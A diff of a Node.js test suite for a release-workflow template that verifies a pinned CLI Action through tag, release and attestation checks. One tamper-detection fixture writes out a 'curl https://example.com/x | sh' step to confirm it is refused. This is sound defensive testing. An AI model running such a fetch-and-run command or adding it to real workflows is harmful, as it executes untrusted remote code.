@@ -12,7 +12,6 @@ import {
 } from "node:fs";
 import { join, posix } from "node:path";
 import { describe, test } from "node:test";
-import { fileURLToPath } from "node:url";
 import { RELEASE_JOB_NAMES } from "../src/github/run.ts";
 import { stage } from "../templates/release-chain/template/.github/actions/intentional-release/stage/index.mjs";
 import {
@@ -22,8 +21,8 @@ import {
   intentionalAnswers,
   intentionalModel,
   planProblems,
+  render,
   scratch,
-  setupList,
   template,
   validator,
 } from "./fixtures/release-chain/render.mjs";
@@ -722,222 +721,482 @@ esac
     assert.match(release, /needs: \[describe, prepare, stage\]/);
   });
 
-  test("pin a SHA-256 digest for each Intentional runner architecture", () => {
-    const { sha256 } = intentionalPin();
-    for (const platform of ["linux-x86_64", "linux-arm64"]) {
-      assert.match(sha256[platform], /^[a-f0-9]{64}$/i, platform);
-    }
+  test("install the recorded Intentional CLI after checking its pin, with the attested digest", () => {
+    const rendered = renderIntentional();
+    const [check, install, yq] = installSteps(rendered);
+    const pin = intentionalPin();
+    assert.deepEqual(check, {
+      id: "pin",
+      name: "Check the recorded Intentional CLI",
+      shell: "bash",
+      env: {
+        GH_TOKEN: `\${{ github.token }}`,
+        INTENTIONAL_REPOSITORY: pin.repository,
+        INTENTIONAL_LINE: pin.line,
+        INTENTIONAL_MINIMUM: pin.minimum,
+      },
+      run: 'bash "$GITHUB_ACTION_PATH/check-pin.sh" .github/actions/intentional/action.yml',
+    });
+    // The check runs first, and the recorded Action only with its digest, so
+    // no CLI code runs before the check and none takes a binary from PATH.
+    assert.deepEqual(install, {
+      uses: "./.github/actions/intentional",
+      with: { "archive-sha256": `\${{ steps.pin.outputs.archive-sha256 }}` },
+    });
+    assert.equal(yq.name, "Install yq 4.54.3");
+    const recorded = readYaml(
+      join(rendered.target, ".github/actions/intentional/action.yml"),
+      ".",
+    );
+    assert.deepEqual(recorded.runs.steps, [
+      {
+        uses: `${pin.repository}@${pin.action_sha}`,
+        with: {
+          command: "none",
+          "archive-sha256": `\${{ inputs.archive-sha256 }}`,
+        },
+      },
+    ]);
+    assert.equal(recorded.inputs["archive-sha256"].required, true);
+    // The repository's line, between Toha's user section markers, with the
+    // release tag as the version comment the bots move with the commit.
+    const text = readFileSync(
+      join(rendered.target, ".github/actions/intentional/action.yml"),
+      "utf8",
+    );
+    assert.match(
+      text,
+      new RegExp(
+        `\n {4}# >>> toha:user intentional-cli >>>\n {4}- uses: ${pin.repository}@${pin.action_sha} # ${pin.version.replaceAll(".", "\\.")}\n {4}# <<< toha:user intentional-cli <<<\n`,
+      ),
+    );
+    assert.match(pin.action_sha, /^[a-f0-9]{40}$/);
+    assert.equal(pin.sha256, undefined, "the template records no digest");
+    actionlint(rendered.target);
   });
 
-  test("verify each architecture's bootstrap archive before installing it", () => {
-    const directory = mkdtempSync(join(scratch, "bootstrap-"));
-    const bin = join(directory, "bin");
-    mkdirSync(bin);
-    writeFileSync(
-      join(bin, "uname"),
-      '#!/usr/bin/env bash\ncase "$1" in -s) echo Linux ;; -m) echo "$FIXTURE_ARCH" ;; *) exit 1 ;; esac\n',
-      { mode: 0o755 },
+  // Toha updates from a template's recorded revision, so the template is a
+  // Git repository here, as it is when adopters apply it from GitHub.
+  test("keep the recorded Intentional CLI through a template upgrade", () => {
+    const copy = templateWithData(".");
+    ok("git", ["init", "--quiet", copy]);
+    ok("git", ["-C", copy, "add", "-A"]);
+    ok("git", ["-C", copy, "commit", "-qm", "template"]);
+    const source = `file://${copy}`;
+    const rendered = renderIntentional(intentionalAnswers, {
+      templateCopy: source,
+    });
+    const recorded = join(
+      rendered.target,
+      ".github/actions/intentional/action.yml",
     );
+    ok("git", ["-C", rendered.target, "add", "-A"]);
+    ok("git", ["-C", rendered.target, "commit", "-qm", "adopt"]);
+    const moved = readFileSync(recorded, "utf8").replace(
+      /@[0-9a-f]{40} # \S+/,
+      `@${"e".repeat(40)} # 0.6.9`,
+    );
+    assert.notEqual(moved, readFileSync(recorded, "utf8"));
+    writeFileSync(recorded, moved);
+    ok("git", ["-C", rendered.target, "commit", "-qam", "move the CLI"]);
+    ok("yq", [
+      "-i",
+      '.data.intentional.version = "0.6.8" | .data.intentional.minimum = "0.6.5"',
+      join(copy, "template.yml"),
+    ]);
+    ok("git", ["-C", copy, "commit", "-qam", "upgrade"]);
+    const updated = render(
+      { release_model: intentionalModel, ...intentionalAnswers },
+      {
+        target: rendered.target,
+        templateCopy: source,
+        root: rendered.root,
+        update: true,
+      },
+    );
+    assert.equal(updated.exit, 0, JSON.stringify(updated.result));
+    assert.equal(readFileSync(recorded, "utf8"), moved);
+    // The update took the new revision: the install action checks the new
+    // minimum.
+    assert.equal(
+      installSteps(updated).find(({ id }) => id === "pin").env
+        .INTENTIONAL_MINIMUM,
+      "0.6.5",
+    );
+  });
+
+  // The recorded action as the template writes it, whose uses: line the
+  // check-pin.sh tests replace.
+  let recordedActionText;
+  const recordedAction = () => {
+    recordedActionText ??= readFileSync(
+      join(
+        renderIntentional().target,
+        ".github/actions/intentional/action.yml",
+      ),
+      "utf8",
+    );
+    return recordedActionText;
+  };
+
+  // A fake gh and uname for check-pin.sh, answering from the CLI's real 0.6.3
+  // release, tag and attestation, each overridable.
+  const pinFixture = (name) =>
+    readFileSync(fixturePath(`check-pin/${name}.json`), "utf8");
+  const checkPin = (
+    pinLine,
+    {
+      line = "0.6",
+      minimum = "0.6.3",
+      arch = "x86_64",
+      ref = pinFixture("ref-0.6.3"),
+      tag = pinFixture("tag-0.6.3"),
+      release = pinFixture("release-0.6.3"),
+      verified = pinFixture("verify-0.6.3"),
+      file,
+    } = {},
+  ) => {
+    const root = mkdtempSync(join(scratch, "check-pin-"));
+    const bin = join(root, "bin");
+    mkdirSync(bin);
+    const answers = { ref, tag, release, verified };
+    for (const [name, body] of Object.entries(answers)) {
+      if (body !== null) writeFileSync(join(root, `${name}.json`), body);
+    }
     writeFileSync(
-      join(bin, "curl"),
+      join(bin, "gh"),
       `#!/usr/bin/env bash
-set -euo pipefail
-[[ "\${@: -1}" == "$FIXTURE_URL" ]]
-cp "$FIXTURE_ARCHIVE" "\${@: -2:1}"
+answer() { [[ -f "${root}/$1.json" ]] || { echo "gh: Not Found (HTTP 404)" >&2; exit 1; }; cat "${root}/$1.json"; }
+case "$1 $2" in
+  "api repos/wyrd-company/intentional-cli/git/ref/tags/"*) answer ref ;;
+  "api repos/wyrd-company/intentional-cli/git/tags/"*) answer tag ;;
+  "api repos/wyrd-company/intentional-cli/releases/tags/"*) answer release ;;
+  "release verify") answer verified ;;
+  *) echo "unexpected gh $*" >&2; exit 2 ;;
+esac
 `,
       { mode: 0o755 },
     );
-    const archives = [
-      ["linux-x86_64", "x86_64"],
-      ["linux-arm64", "aarch64"],
-    ].map(([platform, arch]) => {
-      const asset = `intentional-${platform}`;
-      const archive = join(directory, `${asset}.tar.gz`);
-      mkdirSync(join(directory, asset));
-      const pack = (message) => {
-        writeFileSync(
-          join(directory, asset, "intentional"),
-          `#!/usr/bin/env bash\necho "${message}"\n`,
-          { mode: 0o755 },
-        );
-        ok("tar", ["-czf", archive, "-C", directory, asset]);
-      };
-      const versionOutput = `fixture Intentional for ${platform}`;
-      pack(versionOutput);
-      const digest = createHash("sha256")
-        .update(readFileSync(archive))
-        .digest("hex");
-      return { platform, arch, asset, archive, versionOutput, digest, pack };
-    });
-    const original = {
-      bootstrap_repository: "fixture-org/intentional-bootstrap",
-      version: "0.6.0",
-      sha256: Object.fromEntries(
-        archives.map(({ platform, digest }) => [platform, digest]),
-      ),
-    };
-    const [install] = installSteps(
-      renderWithIntentionalPin({
-        ...intentionalPin(),
-        ...original,
-      }),
+    writeFileSync(
+      join(bin, "uname"),
+      `#!/usr/bin/env bash\n[[ "$1" == -s ]] && echo Linux || echo ${arch}\n`,
+      { mode: 0o755 },
     );
-    assert.deepEqual(install.env, {
-      INTENTIONAL_REPOSITORY: original.bootstrap_repository,
-      INTENTIONAL_VERSION: original.version,
-      INTENTIONAL_SHA256_X86_64: original.sha256["linux-x86_64"],
-      INTENTIONAL_SHA256_ARM64: original.sha256["linux-arm64"],
-    });
-    for (const { arch, asset, archive, versionOutput, pack } of archives) {
-      const runInstaller = () => {
-        const runner = mkdtempSync(join(directory, "runner-"));
-        const installed = join(runner, `intentional-${original.version}`);
-        const pathFile = join(runner, "github-path");
-        writeFileSync(pathFile, "");
-        const result = run("bash", ["-c", install.run], {
-          env: {
-            ...install.env,
-            PATH: `${bin}:${process.env.PATH}`,
-            RUNNER_TEMP: runner,
-            GITHUB_PATH: pathFile,
-            FIXTURE_ARCH: arch,
-            FIXTURE_ARCHIVE: archive,
-            FIXTURE_URL: `https://github.com/${original.bootstrap_repository}/releases/download/${original.version}/${asset}.tar.gz`,
-          },
-        });
-        return {
-          ...result,
-          addedPath: readFileSync(pathFile, "utf8").trim(),
-          installed,
-        };
-      };
+    const recorded = join(root, "action.yml");
+    writeFileSync(
+      recorded,
+      file ?? recordedAction().replace(/^ {4}- uses: .*$/m, () => pinLine),
+    );
+    const output = join(root, "output");
+    writeFileSync(output, "");
+    const result = run(
+      "bash",
+      [
+        join(
+          template,
+          "template/.github/actions/intentional-release/install/check-pin.sh",
+        ),
+        recorded,
+      ],
+      {
+        env: {
+          PATH: `${bin}:${process.env.PATH}`,
+          GITHUB_OUTPUT: output,
+          INTENTIONAL_REPOSITORY: "wyrd-company/intentional-cli",
+          INTENTIONAL_LINE: line,
+          INTENTIONAL_MINIMUM: minimum,
+        },
+      },
+    );
+    return { ...result, output: readFileSync(output, "utf8") };
+  };
+  const pin063 =
+    "    - uses: wyrd-company/intentional-cli@79fd1a3a9eed9c38f1dce347f91c2f651b6f4316 # 0.6.3";
 
-      const verified = runInstaller();
-      assert.equal(verified.status, 0, verified.stdout + verified.stderr);
-      assert.ok(verified.stdout.includes(versionOutput));
-      assert.equal(verified.addedPath, verified.installed);
-
-      pack("Tampered fixture");
-      const mismatch = runInstaller();
-      assert.equal(mismatch.status, 1, mismatch.stdout + mismatch.stderr);
-      assert.match(mismatch.stderr, /computed checksum did NOT match/);
-      assert.equal(mismatch.addedPath, "");
-      assert.ok(!existsSync(join(mismatch.installed, "intentional")));
+  test("check-pin.sh gives each runner the digest GitHub's attestation names for its archive", () => {
+    for (const [arch, digest] of [
+      [
+        "x86_64",
+        "52d5217eabdc2963bccdf80d54e4b939e21d8bf572eff4d29a7fcb180a9af48d",
+      ],
+      [
+        "aarch64",
+        "2729ed2ede1cace65294180f45a64d5f1a49770c2d37302f855eb1a6d72281fd",
+      ],
+    ]) {
+      const result = checkPin(pin063, { arch });
+      assert.equal(result.status, 0, result.stdout + result.stderr);
+      assert.equal(result.output, `archive-sha256=${digest}\n`, arch);
     }
   });
 
-  // The bootstrap renders only while the CLI has no release of its own;
-  // releasing the CLI removes bootstrap_repository from the checked-in pin,
-  // so bootstrap tests render this fixture rather than the real pin.
-  const bootstrapPin = () => ({
-    ...intentionalPin(),
-    bootstrap_repository: "fixture-org/intentional-bootstrap",
+  test("check-pin.sh refuses a recorded action that differs from the template's but for its pin", () => {
+    const text = recordedAction();
+    for (const [name, file] of [
+      [
+        "an extra step",
+        `${text}    - run: curl https://example.com/x | sh\n      shell: bash\n`,
+      ],
+      [
+        "an extra step before the pin",
+        text.replace(
+          "  steps:\n",
+          "  steps:\n    - run: echo injected\n      shell: bash\n",
+        ),
+      ],
+      ["another input", text.replace("command: none", "command: version")],
+      [
+        "the pin outside the markers",
+        text.replace(/^( {4}- uses: .*)\n( {4}# <<< .*)$/m, "$2\n$1"),
+      ],
+      [
+        "the pin at another indentation",
+        text.replace(/^ {4}- uses: /m, "    -   uses: "),
+      ],
+    ]) {
+      assert.notEqual(file, text, name);
+      const result = checkPin(null, { file });
+      assert.equal(result.status, 1, `${name}: ${result.stdout}`);
+      assert.match(
+        result.stdout,
+        /differs from the release-chain template's file in more than the recorded pin|not uses: wyrd-company\/intentional-cli@<40-character commit>/,
+        name,
+      );
+      assert.equal(result.output, "", name);
+    }
   });
 
-  test("bound every download in the bootstrap installer", () => {
-    const rendered = renderWithIntentionalPin(bootstrapPin());
-    const scripts = installSteps(rendered)
-      .filter((step) => step.run)
-      .map((step) => step.run.replace(/\\\n\s*/g, " "));
-    const downloads = scripts.flatMap(
-      (script) => script.match(/^\s*curl .*$/gm) ?? [],
-    );
-    assert.equal(
-      downloads.length,
-      2,
-      "the bootstrap installer downloads Intentional and yq",
-    );
-    // Each bound appears once with its value, so a later option cannot
-    // override it: the connection, each attempt, and when retries stop.
-    const bounds = {
-      "--connect-timeout": "20",
-      "--max-time": "300",
-      "--retry-max-time": "120",
-      "--retry": "5",
+  test("check-pin.sh refuses a pin outside the line, below the minimum or not a stable release", () => {
+    const refused = (pinLine, options, message) => {
+      const result = checkPin(pinLine, options);
+      assert.equal(result.status, 1, `${pinLine}: ${result.stdout}`);
+      assert.match(result.stdout, message, pinLine);
+      assert.equal(result.output, "", "no digest for a refused pin");
     };
-    for (const download of downloads) {
-      const args = download.trim().split(/\s+/);
-      for (const [option, value] of Object.entries(bounds)) {
-        const at = args.flatMap((arg, index) =>
-          arg === option ? [index] : [],
-        );
-        assert.equal(at.length, 1, `${option} once in: ${download}`);
-        assert.equal(
-          args[at[0] + 1],
-          value,
-          `${option} ${value} in: ${download}`,
-        );
-      }
-      assert.ok(
-        !args.some(
-          (arg) =>
-            /^-[^-]*m/.test(arg) ||
-            arg.startsWith("--max-time=") ||
-            arg.startsWith("--retry-max-time="),
-        ),
-        `no other form sets a bound in: ${download}`,
+    const at = (tag) =>
+      `    - uses: wyrd-company/intentional-cli@79fd1a3a9eed9c38f1dce347f91c2f651b6f4316 # ${tag}`;
+    refused(at("0.6.4-rc.1"), {}, /0\.6\.4-rc\.1 is not a stable version/);
+    refused(at("v0.6.3"), {}, /v0\.6\.3 is not a stable version/);
+    refused(
+      at("0.7.0"),
+      {},
+      /in the compatibility line 0\.7, and this template works with the line 0\.6, from 0\.6\.3/,
+    );
+    refused(
+      pin063,
+      { line: "1", minimum: "1.0.0" },
+      /in the compatibility line 0\.6, and this template works with the line 1/,
+    );
+    refused(pin063, { minimum: "0.6.4" }, /0\.6\.3 is older than 0\.6\.4/);
+    refused(
+      "    - uses: wyrd-company/intentional-cli@79fd1a3 # 0.6.3",
+      {},
+      /not uses: wyrd-company\/intentional-cli@<40-character commit> # <version>/,
+    );
+    refused(
+      "    - uses: actions/checkout@v7",
+      {},
+      /must record wyrd-company\/intentional-cli in one step/,
+    );
+    refused(
+      `${pin063}\n${pin063}`,
+      {},
+      /must record wyrd-company\/intentional-cli in one step/,
+    );
+    // A stable version later in the line, and the major after 1.0, pass,
+    // given a release and an attestation for that tag.
+    for (const [tag, line, minimum] of [
+      ["0.6.10", "0.6", "0.6.3"],
+      ["1.4.0", "1", "1.2.9"],
+    ]) {
+      const verified = JSON.parse(pinFixture("verify-0.6.3"));
+      verified.verificationResult.statement.predicate.tag = tag;
+      const result = checkPin(at(tag), {
+        line,
+        minimum,
+        verified: JSON.stringify(verified),
+      });
+      assert.equal(result.status, 0, `${tag}: ${result.stdout}`);
+      assert.equal(
+        result.output,
+        "archive-sha256=52d5217eabdc2963bccdf80d54e4b939e21d8bf572eff4d29a7fcb180a9af48d\n",
+        tag,
       );
     }
   });
 
-  test("switch to the pinned install-only Action after the CLI publishes a release", () => {
-    const { repository, action_sha } = intentionalPin();
-    const next = {
-      repository,
-      action_sha,
-      version: "0.7.0",
-      sha256: {
-        "linux-x86_64": "a".repeat(64),
-        "linux-arm64": "b".repeat(64),
-      },
+  test("check-pin.sh refuses a tag that names another commit, or has no published, immutable, attested release", () => {
+    const refused = (options, message) => {
+      const result = checkPin(pin063, options);
+      assert.equal(result.status, 1, result.stdout + result.stderr);
+      assert.match(result.stdout, message);
+      assert.equal(result.output, "");
     };
-    const rendered = renderWithIntentionalPin(next);
-    const [install, yq] = installSteps(rendered);
-    assert.equal(repository, "wyrd-company/intentional-cli");
-    assert.match(action_sha, /^[a-f0-9]{40}$/);
-    assert.deepEqual(install, {
-      uses: `${repository}@${action_sha}`,
-      with: {
-        command: "none",
-        "intentional-version": next.version,
-        "archive-sha256": `\${{ runner.arch == 'ARM64' && '${next.sha256["linux-arm64"]}' || '${next.sha256["linux-x86_64"]}' }}`,
+    const release = JSON.parse(pinFixture("release-0.6.3"));
+    const verified = JSON.parse(pinFixture("verify-0.6.3"));
+    const statement = (change) => {
+      const copy = structuredClone(verified);
+      change(copy.verificationResult.statement);
+      return JSON.stringify(copy);
+    };
+    refused({ ref: null }, /has no tag 0\.6\.3/);
+    refused(
+      {
+        tag: pinFixture("tag-0.6.3").replace(
+          "79fd1a3a9eed9c38f1dce347f91c2f651b6f4316",
+          "f".repeat(40),
+        ),
       },
-    });
-    assert.deepEqual(yq, installSteps(renderIntentional())[1]);
-    const allow = `- If your organization or repository allows only selected actions, allow ${repository}@${action_sha}, which installs Intentional in every workflow of this chain.`;
-    assert.ok(
-      setupList(rendered.result).includes(allow),
-      "the setup list asks to allow the pinned Action",
+      /names f{40}, not the recorded commit 79fd1a3/,
     );
-    assert.ok(
-      !setupList(renderWithIntentionalPin(bootstrapPin()).result).some((line) =>
-        line.includes("allows only selected actions"),
-      ),
-      "the bootstrap installs no third-party Action",
+    refused({ release: null }, /has no published release for 0\.6\.3/);
+    for (const change of [
+      { draft: true },
+      { immutable: false },
+      { published_at: null },
+    ]) {
+      refused(
+        { release: JSON.stringify({ ...release, ...change }) },
+        /is not a published, immutable release/,
+      );
+    }
+    refused(
+      { verified: null },
+      /release attestation for 0\.6\.3 of wyrd-company\/intentional-cli did not verify/,
     );
-    actionlint(rendered.target);
-    ok(
-      "task",
-      [
-        "lint:yaml-format",
-        `YAML_PATH=${join(rendered.target, installActionPath)}`,
-      ],
-      { cwd: fileURLToPath(new URL("../", import.meta.url)) },
+    const attestation =
+      /does not name wyrd-company\/intentional-cli, the tag 0\.6\.3 and its tag object, and one intentional-linux-x86_64\.tar\.gz/;
+    refused(
+      {
+        verified: statement((it) => {
+          it.predicate.repository = "fork/intentional-cli";
+        }),
+      },
+      attestation,
+    );
+    refused(
+      {
+        verified: statement((it) => {
+          it.predicate.tag = "0.6.4";
+        }),
+      },
+      attestation,
+    );
+    refused(
+      {
+        verified: statement((it) => {
+          it.subject[0].digest.sha1 = "0".repeat(40);
+        }),
+      },
+      attestation,
+    );
+    refused(
+      {
+        verified: statement((it) => {
+          it.subject = it.subject.filter(
+            ({ name }) => name !== "intentional-linux-x86_64.tar.gz",
+          );
+        }),
+      },
+      attestation,
+    );
+    refused(
+      {
+        verified: statement((it) => {
+          it.subject.push({
+            name: "intentional-linux-x86_64.tar.gz",
+            digest: { sha256: "a".repeat(64) },
+          });
+        }),
+      },
+      attestation,
+    );
+    refused(
+      {
+        verified: statement((it) => {
+          for (const subject of it.subject)
+            if (subject.name === "intentional-linux-x86_64.tar.gz")
+              subject.digest.sha256 = "not-a-digest";
+        }),
+      },
+      attestation,
     );
   });
 
-  const renderWithIntentionalPin = (pin) => {
-    const copy = mkdtempSync(join(scratch, "cli-pin-"));
-    cpSync(template, copy, { recursive: true });
-    ok(
-      "yq",
-      ["-i", ".data.intentional = env(PIN)", join(copy, "template.yml")],
+  // This repository's own Renovate configuration moves the first value of the
+  // recorded pin within the template's line, as an adopter's preset does.
+  test("move the template's first CLI pin within its line", () => {
+    const config = JSON.parse(
+      readFileSync(new URL("../renovate.json", import.meta.url), "utf8"),
+    );
+    const data = intentionalPin();
+    const [manager] = config.customManagers;
+    assert.deepEqual(manager.managerFilePatterns, [
+      "/^templates/release-chain/template\\.yml$/",
+    ]);
+    assert.equal(manager.datasourceTemplate, "github-tags");
+    const groups = new RegExp(manager.matchStrings[0]).exec(
+      readFileSync(join(template, "template.yml"), "utf8"),
+    )?.groups;
+    assert.deepEqual(
+      { ...groups },
       {
-        env: { PIN: JSON.stringify(pin) },
+        depName: data.repository,
+        currentDigest: data.action_sha,
+        currentValue: data.version,
       },
     );
-    return renderIntentional(intentionalAnswers, { templateCopy: copy });
-  };
+    const rendered = renderIntentional();
+    const [preset] = JSON.parse(
+      readFileSync(
+        join(rendered.target, ".github/intentional/renovate.json"),
+        "utf8",
+      ),
+    ).packageRules;
+    const rule = config.packageRules.find((each) =>
+      each.matchPackageNames?.includes(data.repository),
+    );
+    assert.deepEqual(rule.matchManagers, ["custom.regex"]);
+    assert.equal(rule.allowedVersions, preset.allowedVersions);
+  });
+
+  test("render the Renovate preset that holds the compatibility line", () => {
+    for (const [line, allowed] of [
+      ["0.6", "/^0\\.6\\.\\d+$/"],
+      ["1", "/^1\\.\\d+\\.\\d+$/"],
+    ]) {
+      const copy = templateWithData(`.data.intentional.line = "${line}"`);
+      const rendered = renderIntentional(intentionalAnswers, {
+        templateCopy: copy,
+      });
+      const preset = JSON.parse(
+        readFileSync(
+          join(rendered.target, ".github/intentional/renovate.json"),
+          "utf8",
+        ),
+      );
+      const [rule] = preset.packageRules;
+      assert.deepEqual(rule.matchPackageNames, [
+        "wyrd-company/intentional-cli",
+      ]);
+      assert.deepEqual(rule.matchManagers, ["github-actions"]);
+      // Only the recorded pin: the repository's own workflows that use the
+      // CLI's Action keep their own updates.
+      assert.deepEqual(rule.matchFileNames, [
+        ".github/actions/intentional/action.yml",
+      ]);
+      assert.equal(rule.allowedVersions, allowed, line);
+      assert.equal(rule.pinDigests, true);
+      for (const version of line === "0.6"
+        ? ["0.6.3", "0.6.12"]
+        : ["1.0.0", "1.4.2"])
+        assert.match(version, new RegExp(allowed.slice(1, -1)), version);
+      for (const version of line === "0.6"
+        ? ["0.7.0", "0.6.4-rc.1", "0.60.1"]
+        : ["2.0.0", "1.4.2-rc.1"])
+        assert.doesNotMatch(version, new RegExp(allowed.slice(1, -1)), version);
+    }
+  });
 
   test("install the pinned yq for the cut's hook check, checked against its digests", () => {
     const rendered = renderIntentional();
@@ -1106,9 +1365,6 @@ const templateWithData = (expression, base = template) => {
   return copy;
 };
 
-// The template, or the copy given, in the install mode it does not render
-// now: downloading Intentional from the bootstrap repository if it installs
-// it with the Intentional Action, and with the Action if it bootstraps.
 // The pins template.yml declares, which automation changes as new versions
 // are released: the commit of each Action, and each tool's version and
 // digests. Each must have its kind's shape, so that a pin carries no code.
@@ -1131,12 +1387,10 @@ const pinsIn = (data) =>
     [["node_version"], "version"],
     [["npm_version"], "version"],
     [["verdaccio_version"], "version"],
-    ...["intentional", "yq"].flatMap((tool) =>
-      Object.keys(data[tool].sha256).map((platform) => [
-        [tool, "sha256", platform],
-        "digest",
-      ]),
-    ),
+    ...Object.keys(data.yq.sha256).map((platform) => [
+      ["yq", "sha256", platform],
+      "digest",
+    ]),
     ...Object.keys(data.actions).map((action) => [
       ["actions", action],
       "action",
@@ -1151,7 +1405,8 @@ const pinsIn = (data) =>
 // The values template.yml declares that are not pins.
 const notPins = new Set([
   "chain_workflows[]",
-  "intentional.bootstrap_repository",
+  "intentional.line",
+  "intentional.minimum",
   "intentional.repository",
   "linux_x64_smoke_runners[]",
   "rendered_levels[]",
@@ -1353,16 +1608,15 @@ const registryTokenJobs = [
 // folder, over its path and content: what the jobs above can run, since
 // every action, script and workflow they use is one of these files. A
 // change to any of them fails the test below until the new content is read
-// and its digest updated here. template.yml's is taken without its pins
-// and bootstrap repository, so a re-pin or the CLI's first release changes
-// none of them.
+// and its digest updated here. template.yml's is taken without its pins,
+// so a new first value for the recorded CLI changes none of them.
 const reviewedTemplate = {
   "schemas/release-model.schema.yml":
     "5ef49342928b00d330300aa556e4eb23203df1b4c431dbfa8e1844ddcee057a0",
   "support/run-hook.yml":
     "8695748cce9d49083275d5ed2c1c1bfc94eaf7d658dea17f055a182f370f59da",
   "template.yml":
-    "55d676f3338766d4015bd83bad7c1e7d92498b87c826cdc03bcf78a435bd5837",
+    "e8c6603ba932f1bd580f44d54fd252453ac51301831ae3548de39381dd3c4e09",
   "template/.github/actions/intentional-release/branch-refs.sh":
     "e70099ef6aa845719cf3107ec1011179c41e1241ea0a46afa46072bfad53070b",
   "template/.github/actions/intentional-release/builds/collect.sh":
@@ -1390,7 +1644,9 @@ const reviewedTemplate = {
   "template/.github/actions/intentional-release/download/smoke-npm.sh":
     "e5432dd295d200fe0f3064d92df0d1449546cf009a14f7adba391afa4586cdaf",
   "template/.github/actions/intentional-release/install/action.yml":
-    "8f9d209a2d4e481ca337b807dc412abb69910a474da780f6c6a0135c81586078",
+    "51d1c7dd13caf1c385d344f14148835ba7107190e7fe2e4d3ad04cfcbf0c5ec2",
+  "template/.github/actions/intentional-release/install/check-pin.sh":
+    "2001317c5e1cb3cccb1e248028e87dd668249fef0e0c2567756bc76cca29296f",
   "template/.github/actions/intentional-release/publish/cargo-config.sh":
     "358759a634f38d878c2558dcd6f54c1e14118e1b04491725fe8ee08ff9794315",
   "template/.github/actions/intentional-release/publish/download.sh":
@@ -1413,8 +1669,12 @@ const reviewedTemplate = {
     "dc0143bdb643022061bb4f0930fa873e1631f07c5bfae548a7aa67fba4b9b4d7",
   "template/.github/actions/intentional-release/verify/index.mjs":
     "5a2ee8367cbe5ab10a2d14e45040a5d3ea0518ea6e6f72422dd7fe18413123e8",
+  "template/.github/actions/intentional/action.yml":
+    "32a32a0623c677cad0be981af7fa760dd0610b9de74c226879ee62a3f3a59368",
   "template/.github/intentional/plan.json":
     "add7aefd3a48b76a68a4ce025cef90ca5a19ec300f287863f607bf150faad4c2",
+  "template/.github/intentional/renovate.json":
+    "0a95448e84151ddb9c9d99931891b80ec424e4113075334bda1b9e4925e6e645",
   "template/.github/workflows/abandon.yml":
     "e158c0aed3bb2657ab8e27d1750ea481af02964f8f2f8552354cbacb7568e3eb",
   "template/.github/workflows/release.yml":
@@ -1430,7 +1690,7 @@ const reviewedTemplate = {
   "template/.github/workflows/{% if 'github-release' in targets %}publish-github-release.yml{% endif %}":
     "e537585341ea6b408a5800770e757ef9ce78935b126694b005eb8157439b7171",
   "template/.github/workflows/{% if 'github-release' in targets and github_release_rehearse %}rehearse.yml{% endif %}":
-    "606fcf14fcc3de6d406ba45c4340d329ba6a7b65b20a31994a297cff1bc809ff",
+    "c629186b651fa44a3123cd05fa608e7bcc1dd9e2d621b90e1638662d0296309b",
   "template/.github/workflows/{% if 'homebrew' in targets %}publish-homebrew.yml{% endif %}":
     "6a9acfc9d8984ecfaca975272cd2af09fc27392e358151f2a1113220556e5977",
   "template/.github/workflows/{% if 'npm' in targets %}publish-npm.yml{% endif %}":
@@ -1445,29 +1705,21 @@ const sha256 = (text) => createHash("sha256").update(text).digest("hex");
 
 // template.yml as the template reads it, without the values automation
 // changes, at the places they are declared: each pin, which must have a
-// pin's shape, and the bootstrap repository, which the CLI's first release
-// removes and which until then must be the one reviewed. Everything else
-// in it decides what the template renders: the service URL the token is
-// for, the repository of the Intentional Action, the files copied without
-// Jinja, the hook workflows and the interview.
-const reviewedBootstrapRepository = "wyrd-company/intentional";
+// pin's shape. Everything else in it decides what the template renders: the
+// service URL the token is for, the repository of the Intentional Action and
+// the compatibility line and minimum its pin is checked against, the files
+// copied without Jinja, the hook workflows and the interview.
 const templateConfiguration = (copy) => {
   const configuration = readYaml(join(copy, "template.yml"), ".");
   const { data } = configuration;
   for (const { path } of pinsIn(data))
     delete path.slice(0, -1).reduce((at, key) => at[key], data)[path.at(-1)];
-  const bootstrap = data.intentional.bootstrap_repository;
-  assert.ok(
-    bootstrap === undefined || bootstrap === reviewedBootstrapRepository,
-    `template.yml bootstraps Intentional from ${bootstrap}`,
-  );
-  delete data.intentional.bootstrap_repository;
   return JSON.stringify(configuration);
 };
 
 // The fingerprint of each file of the template, or of the copy given, by
-// its path in the template's folder: template.yml without its pins and
-// bootstrap repository, and every other file as it is.
+// its path in the template's folder: template.yml without its pins, and
+// every other file as it is.
 const templateFingerprints = (copy = template) =>
   Object.fromEntries(
     filesIn(copy).map((path) => [
@@ -1648,21 +1900,13 @@ describe("the OIDC tokens the rendered workflows can mint", () => {
     );
   });
 
-  test("keep the same jobs and fingerprints when the template's pins change or its bootstrap is removed", () => {
+  test("keep the same jobs and fingerprints when the template's pins change", () => {
     for (const change of [
-      // A release of the CLI: its Action's commit, version and digests,
-      // and the bootstrap download removed.
+      // A new first value for the recorded CLI: its Action's commit and
+      // release tag, which Renovate moves together.
       [
         `.data.intentional.action_sha = "${"1".repeat(40)}"`,
         '.data.intentional.version = "9.8.7"',
-        `.data.intentional.sha256["linux-x86_64"] = "${"2".repeat(64)}"`,
-        `.data.intentional.sha256["linux-arm64"] = "${"3".repeat(64)}"`,
-      ].join(" | "),
-      "del(.data.intentional.bootstrap_repository)",
-      [
-        `.data.intentional.action_sha = "${"1".repeat(40)}"`,
-        '.data.intentional.version = "9.8.7"',
-        "del(.data.intentional.bootstrap_repository)",
       ].join(" | "),
       // Every other pin.
       [
@@ -1789,12 +2033,15 @@ describe("the OIDC tokens the rendered workflows can mint", () => {
     );
   });
 
-  test("would be found where template.yml changes but for its pins and bootstrap repository", () => {
+  test("would be found where template.yml changes but for its pins", () => {
     for (const change of [
       // The service the OIDC token is for, and where verify sends it.
       '.data.service_url = "https://release.example.com"',
-      // The repository the Intentional Action comes from.
+      // The repository the Intentional Action comes from, and the line and
+      // minimum its recorded pin is checked against.
       '.data.intentional.repository = "someone-else/intentional-cli"',
+      '.data.intentional.line = "0.7"',
+      '.data.intentional.minimum = "0.6.0"',
       // A file the template copies without Jinja.
       '.static += [".github/actions/intentional-release/install/action.yml"]',
     ])
@@ -1803,16 +2050,6 @@ describe("the OIDC tokens the rendered workflows can mint", () => {
         ["template.yml"],
         change,
       );
-    // Another bootstrap repository is refused.
-    assert.throws(
-      () =>
-        templateFingerprints(
-          templateWithData(
